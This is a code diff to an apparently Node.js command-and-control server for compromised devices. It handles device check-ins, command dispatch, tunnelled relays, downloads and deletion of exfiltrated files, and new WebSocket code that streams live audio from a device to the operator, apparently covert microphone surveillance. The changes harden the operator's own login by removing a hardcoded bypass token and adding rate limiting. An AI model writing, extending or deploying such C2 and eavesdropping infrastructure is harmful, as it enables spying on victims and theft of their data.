@@ -9,6 +9,7 @@ const fs = require('fs');
 const jwt = require('jsonwebtoken');
 
 const authRoutes = require('./routes/auth');
+const { loginLimiter } = require('./routes/auth');
 const { requireAuth, ACCESS_SECRET } = require('./middleware/auth');
 
 const app = express();
@@ -95,7 +96,12 @@ const UPLOADS_DIR = path.join(__dirname, 'uploads');
 if (!fs.existsSync(UPLOADS_DIR)) {
     fs.mkdirSync(UPLOADS_DIR, { recursive: true });
 }
-app.use('/c2/downloads', express.static(UPLOADS_DIR));
+app.use('/c2/downloads', (req, res, next) => {
+    if (!isAuthenticated(req)) {
+        return res.status(401).json({ error: 'Unauthorized' });
+    }
+    return next();
+}, express.static(UPLOADS_DIR));
 
 const devices = new Map();
 const commandQueues = new Map();
@@ -212,8 +218,7 @@ function isAuthenticated(req) {
             return true;
         } catch (e) {}
     }
-    const token = getCookie(req.headers?.cookie, 'c2_auth_token');
-    return token === 'AUTH_OK_1337';
+    return false;
 }
 
 function dispatchCommand(deviceId, cmd) {
@@ -531,10 +536,32 @@ app.get(['/terminal/targets', '/proxy/terminal/targets'], (req, res) => {
 });
 
 // AUTHENTICATION GUARD MIDDLEWARE FOR OPERATOR ROUTES
-// Bypassed: Authentication is handled exclusively on-device via PasswordHasher / FirebaseConfig
 app.use((req, res, next) => {
-    return next();
+    const p = req.path || '/';
+    // Allow public auth routes, static C2 UI assets, and device check-in/tunnel routes
+    if (
+        p === '/login' || p === '/logout' || p === '/rotate' ||
+        p.startsWith('/api/auth/') ||
+        p.startsWith('/checkin') || p.startsWith('/api/checkin') ||
+        p.startsWith('/upload') || p.startsWith('/api/upload') ||
+        p.startsWith('/tunnel-poll') || p.startsWith('/tunnel-response') ||
+        (p === '/' && (req.query.ip || req.query.device || req.query.model || req.query.deviceId))
+    ) {
+        return next();
+    }
+
+    if (isAuthenticated(req)) {
+        return next();
+    }
+
+    const acceptsJson = (req.headers.accept || '').includes('application/json') || req.xhr;
+    if (p.startsWith('/api/') || p.startsWith('/terminal/targets') || p.startsWith('/proxy/audio/') || acceptsJson) {
+        return res.status(401).json({ error: 'Unauthorized' });
+    }
+    return res.redirect('/login');
 });
+
+app.post('/proxy/login', loginLimiter);
 
 // Delete Exfiltrated File Endpoint
 app.post('/api/delete-exfil', (req, res) => {
@@ -954,6 +981,7 @@ app.all('*', (req, res) => {
         method: req.method,
         path: relayPath,
         cookie: req.headers.cookie || '',
+        clientIp: req.ip || '',
         body: requestBody,
         bodyEncoding: bodyEncoding,
         contentType: contentType || 'application/x-www-form-urlencoded'
@@ -974,6 +1002,8 @@ const WebSocket = require('ws');
 
 const server = http.createServer(app);
 const wss = new WebSocket.Server({ server, path: '/ws' });
+const deviceAudioSockets = new Map(); // deviceId -> WebSocket
+const browserAudioClients = new Map(); // deviceId -> Set<WebSocket>
 
 // 25s Ping/Pong Keep-Alive Interval to prevent Render / Railway / Fly.io proxy timeouts
 const wsKeepAliveInterval = setInterval(() => {
@@ -984,9 +1014,89 @@ const wsKeepAliveInterval = setInterval(() => {
     });
 }, 25000);
 
-wss.on('connection', (ws) => {
+wss.on('connection', (ws, req) => {
     ws.isAlive = true;
     ws.on('pong', () => { ws.isAlive = true; });
+
+    let role = '';
+    let deviceId = '';
+    try {
+        const parsed = new URL(req.url, 'http://localhost');
+        role = parsed.searchParams.get('role') || '';
+        deviceId = parsed.searchParams.get('deviceId') || '';
+    } catch (e) {}
+
+    if (role === 'device' && deviceId) {
+        const prev = deviceAudioSockets.get(deviceId);
+        if (prev && prev !== ws && prev.readyState === WebSocket.OPEN) {
+            try { prev.close(1000, 'replaced'); } catch (e) {}
+        }
+        deviceAudioSockets.set(deviceId, ws);
+
+        // If browser listeners are already waiting, start audio immediately
+        const listeners = browserAudioClients.get(deviceId);
+        if (listeners && listeners.size > 0) {
+            try { ws.send(JSON.stringify({ type: 'audio_start' })); } catch (e) {}
+        }
+
+        ws.on('message', (data, isBinary) => {
+            if (!isBinary) return;
+            const clients = browserAudioClients.get(deviceId);
+            if (!clients || clients.size === 0) return;
+            clients.forEach(client => {
+                if (client.readyState === WebSocket.OPEN) {
+                    client.send(data, { binary: true });
+                }
+            });
+        });
+
+        ws.on('close', () => {
+            if (deviceAudioSockets.get(deviceId) === ws) {
+                deviceAudioSockets.delete(deviceId);
+            }
+        });
+    } else if (role === 'browser' && deviceId) {
+        if (!isAuthenticated(req)) {
+            ws.close(4401, 'Unauthorized');
+            return;
+        }
+        if (!browserAudioClients.has(deviceId)) {
+            browserAudioClients.set(deviceId, new Set());
+        }
+        const clients = browserAudioClients.get(deviceId);
+        clients.add(ws);
+
+        const devWs = deviceAudioSockets.get(deviceId);
+        if (devWs && devWs.readyState === WebSocket.OPEN) {
+            try { devWs.send(JSON.stringify({ type: 'audio_start' })); } catch (e) {}
+        }
+
+        ws.on('message', (data, isBinary) => {
+            const dev = deviceAudioSockets.get(deviceId);
+            if (!dev || dev.readyState !== WebSocket.OPEN) return;
+            if (isBinary) {
+                dev.send(data, { binary: true });
+            } else {
+                try {
+                    const msg = JSON.parse(data.toString('utf8'));
+                    if (msg.type === 'audio_start' || msg.type === 'audio_stop') {
+                        dev.send(JSON.stringify({ type: msg.type }));
+                    }
+                } catch (e) {}
+            }
+        });
+
+        ws.on('close', () => {
+            clients.delete(ws);
+            if (clients.size === 0) {
+                browserAudioClients.delete(deviceId);
+                const dev = deviceAudioSockets.get(deviceId);
+                if (dev && dev.readyState === WebSocket.OPEN) {
+                    try { dev.send(JSON.stringify({ type: 'audio_stop' })); } catch (e) {}
+                }
+            }
+        });
+    }
 });
 
 wss.on('close', () => {
